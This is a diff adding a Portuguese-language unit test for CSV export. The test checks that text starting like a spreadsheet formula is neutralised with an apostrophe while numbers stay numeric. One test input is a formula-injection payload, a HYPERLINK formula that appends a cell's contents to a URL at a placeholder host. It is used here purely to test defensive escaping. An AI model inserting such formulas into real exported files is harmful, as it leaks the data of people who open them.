@@ -12,6 +12,20 @@ describe('planilha CSV', () => {
     expect(csv.slice(1)).toBe('Item;Qtd\r\n"Capinha ""Anti Impacto""; preta";3\r\n;0\r\n');
   });
 
+  it('texto que começa como fórmula ganha apóstrofo; números continuam números', () => {
+    const csv = textoCsv([
+      ['=HYPERLINK("http://site/?"&A2;"ver")', '+55 11 9999', '-ABC', '@SOMA(A1)'],
+      ['\t=1+1', '\r=1+1', 'Capinha = preta', valorPlanilha(-1250)],
+      ['-12,50', '-3', -3, 0],
+    ]);
+    expect(csv.slice(1)).toBe(
+      `"'=HYPERLINK(""http://site/?""&A2;""ver"")";'+55 11 9999;'-ABC;'@SOMA(A1)\r\n` +
+        // O CR dentro do campo obriga as aspas; o apóstrofo vem antes dele.
+        `'\t=1+1;"'\r=1+1";Capinha = preta;-12,50\r\n` +
+        '-12,50;-3;-3;0\r\n',
+    );
+  });
+
   it('nome de arquivo sem acentos nem símbolos', () => {
     expect(nomeDeArquivo('Relatório — Vendas por dia (março)')).toBe(
       'relatorio-vendas-por-dia-marco',
